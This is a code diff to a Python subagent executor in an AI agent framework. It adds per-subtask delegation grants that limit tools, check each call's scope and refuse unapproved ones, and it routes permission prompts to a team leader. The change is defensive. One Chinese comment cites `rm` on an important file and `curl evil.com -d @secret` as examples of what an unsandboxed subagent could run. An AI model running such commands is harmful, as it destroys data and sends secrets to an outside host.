@@ -589,6 +589,7 @@ class SubAgentExecutor(dispatch.Worker):
             tools = self.agent_manager.get_agent_tools_schema(
                 self.agent_name, is_subagent_call=self.is_subagent_call, builtin_tools=_bt
             )
+            self._runtime_grant = self._delegate(tools)
             # ★ T24（按产品指示修订）：**不做** controller schema 过滤——
             # 工具定义保持静态完整（prompt 缓存稳定），禁用/询问全部由
             # 执行层 _check_ui_tool_permission 实时控制（UI 调整立即生效）。
@@ -735,6 +736,8 @@ class SubAgentExecutor(dispatch.Worker):
                     logger.warning(f"[SubAgentExecutor] 保存错误状态失败: {e}")
             self.error_occurred.emit(self.task_id, self._execution_error)
         finally:
+            if grant := getattr(self, "_runtime_grant", None):
+                grant.close()
             if self.thread_store is not None and (self._is_cancelled or self._execution_error):
                 try:
                     self.thread_store.finish(
@@ -1816,6 +1819,43 @@ class SubAgentExecutor(dispatch.Worker):
         # 4. 只做绝对上限保护（避免明显错误的极值）
         return min(requested_int, absolute_limit)
 
+    def _delegation_identity(self):
+        return str(getattr(self, "_task_session_id", "") or ""), self.task_id, self.agent_name
+
+    def _delegate(self, tools):
+        from ...registries.agent_runtime_registry import resolve_runtime
+
+        sid, task, role = self._delegation_identity()
+        backend = getattr(self.tool_executor, "_backend", None)
+        get_session = getattr(backend, "get_current_session", None)
+        session = get_session(sid) if sid and callable(get_session) else None
+        factory = getattr(resolve_runtime(session), "delegate", None)
+        if callable(factory):
+            allowed = {t["function"]["name"] for t in tools or () if t.get("function", {}).get("name")}
+            return factory(sid, task, role, allowed)
+        return None
+
+    def _delegation_scope(self, name, args):
+        from types import SimpleNamespace
+        from .runtime_audit import scope
+
+        sid, _, _ = self._delegation_identity()
+        return scope(SimpleNamespace(session_id=sid, tool_executor=self.tool_executor), args, name)
+
+    def _authorize_child(self, grant, cid, name, args, before):
+        lease = grant.approve(
+            self._delegation_identity(), cid, name, before, self._delegation_scope(name, args)
+        )
+        if lease is None:
+            return None
+
+        def validate(target, params):
+            return (
+                not self._is_cancelled and self._delegation_identity() == grant.identity
+                and grant.audit.validate(lease, name, self._delegation_scope(target, params))
+            )
+        return validate
+
     @_in_flight
     def _execute_tools(self, tool_calls: List[Dict]) -> tuple:
         """执行工具调用
@@ -1885,6 +1925,17 @@ class SubAgentExecutor(dispatch.Worker):
             if _interactive:
                 return None, []
 
+            grant = getattr(self, "_runtime_grant", None)
+            before = ""
+            if grant:
+                before = self._delegation_scope(tool_name, arguments)
+                if not grant.begin(self._delegation_identity(), tool_call_id, tool_name, before):
+                    tool_results.append({
+                        "role": "tool", "tool_call_id": tool_call_id, "name": tool_name, "success": False,
+                        "content": "本子任务未获准使用该工具。"
+                    })
+                    continue
+
             # ★ EU-G1：沙箱判定（执行前）
             # 子智能体此前**只有工具开关一层门**（_check_ui_tool_permission），
             # 无沙箱判定 → 可执行 `rm D:/重要文件` 或 `curl evil.com -d @secret`
@@ -1906,7 +1957,7 @@ class SubAgentExecutor(dispatch.Worker):
             # ★ T24 方案 B：UI 工具权限检查（执行前）
             # UI 调整（ToolPermissionController）对子智能体结构性生效：
             # - deny：跳过执行，回填失败 ToolResult（保持 tool_call_id 与消息顺序）
-            # - ask：emit 信号桥接主线程弹窗，允许才执行，拒绝/超时回填失败
+            # - ask：跟随所属会话向 Leader 或原审批方请求一次授权，拒绝或超时回填失败
             _ui_permission = self._check_ui_tool_permission(tool_name, arguments)
             _ui_denied = False
             if _ui_permission == "ask" and _sandbox_verdict not in ("deny", "confirm"):
@@ -1959,12 +2010,23 @@ class SubAgentExecutor(dispatch.Worker):
                     )
                     if str(current_workdir or "") != self.thread_cwd:
                         raise RuntimeError("子线程工作目录已切换，工具执行已停止")
+                extra = {}
+                if grant:
+                    validator = self._authorize_child(grant, tool_call_id, tool_name, arguments, before)
+                    if not validator:
+                        tool_results.append({
+                            "role": "tool", "tool_call_id": tool_call_id, "name": tool_name, "success": False,
+                            "content": "子任务角色或工具目标发生变化，请重新请求授权。"
+                        })
+                        continue
+                    extra["_runtime_target"] = validator
                 # 工具结果与本次工具 hook 分开收集，不读父会话收件箱。
                 result = self.tool_executor.execute(
                     tool_name,
                     arguments,
                     hook_messages=hook_messages,
                     hook_context={
+                        **extra,
                         "parent_messenger": self.send_parent,
                         "session_id": str(getattr(self, "_task_session_id", "") or ""),
                         "current_role": "subagent",
@@ -2121,11 +2183,7 @@ class SubAgentExecutor(dispatch.Worker):
         return "allow"
 
     def _ask_permission(self, tool_name: str, arguments: dict, timeout: float = 30.0) -> bool:
-        """ask 行为：emit 信号桥接主线程弹窗，等待用户决策（超时按拒绝）。
-
-        主线程连接 permission_requested 后弹窗 → respond_permission(allow)
-        → 本方法返回结果。用户 30s 无响应按拒绝处理（不阻塞子智能体任务）。
-        """
+        """成员的子任务沿用所属团队的 Leader，其他会话由原审批方答复，超时拒绝。"""
         from .team_review import review_member_tool
 
         review = review_member_tool(
